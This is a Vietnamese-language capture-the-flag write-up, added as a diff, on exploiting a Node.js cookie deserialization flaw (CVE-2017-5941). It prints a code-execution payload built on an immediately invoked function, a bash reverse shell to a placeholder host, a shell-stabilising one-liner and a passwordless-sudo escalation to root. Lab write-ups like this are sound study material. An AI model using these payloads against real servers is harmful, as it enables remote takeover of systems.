@@ -1,0 +1,40 @@
+Đây là lab liên quan đến lỗi unserialize của Node.js
+Dirsearch không tìm thấy endpoint nào ,nmap thì thấy chỉ web server đang open ở port 80
+UX/UI có một fields để điền email . View page source thì thấy đoạn code javascript sau
+
+<script>
+    document.getElementById("signup").addEventListener("click", function() {
+	var date = new Date();
+    	date.setTime(date.getTime()+(-1*24*60*60*1000));
+    	var expires = "; expires="+date.toGMTString();
+    	document.cookie = "session=foobar"+expires+"; path=/";
+    	const Http = new XMLHttpRequest();
+        console.log(location);
+        const url=window.location.href+"?email="+document.getElementById("fname").value;
+        Http.open("POST", url);
+        Http.send();
+	setTimeout(function() {
+		window.location.reload();
+	}, 500);
+    }); 
+    </script>
+
+workflow: tạo session cookie mới , tạo expires trong quá khứ (hết hạn) => xóa cookie 
+hiện tại trước khi gửi req mới , dùng burp để bắt req sau khi gửi giá trị aaa ,thì thấy
+request đến / tự động có giá trị cookie được base64 encode, decode được  {"email":"aaa"}
+Search thử lỗi liên quan đến node.js decode cookie vuln thì thấy có thể nó đang bị lỗi
+trong quá trình deserialize (CVE-2017-5941) , khai tác bằng cách sử dụng IIFE in javascript
+Ví dụ như sau 
+=> có thể thực hiện lệnh ngay trong câu khai báo
+Tìm được trong bài viết payload như sau 
+ {"email" : "function(){require('child_process').exec('ls /', function(error,
+stdout, stderr) { console.log(stdout) });"} 
+Base64 encode bằng cyberchef rồi bỏ vào thì thấy trang render undefined => Payload đã được thực
+thi , kết quả này là do cmd bị lỗi ( có thể là không có ) ls /
+Note: nếu trả về Guest thì payload chưa được thực thi , có thể sai ở đâu đó
+Như vậy sẽ tạo một reverse shell trên máy để connect với server 
+{"email": "function(){require('child_process').exec('bash -c \"bash -i >& /dev/tcp/your-ip/your-port 0>&1 \"');}()"}
+Thấy connect thành công , stablize connect bằng
+python3 -c 'import pty;pty.spawn("/bin/bash")'
+Đọc được flag đầu tiên ở /dylan/user.txt. Sau đó sudo -l thấy nopasswd
+Sudo su root sau đó đọc flag thứ hai ở /root/root.txt
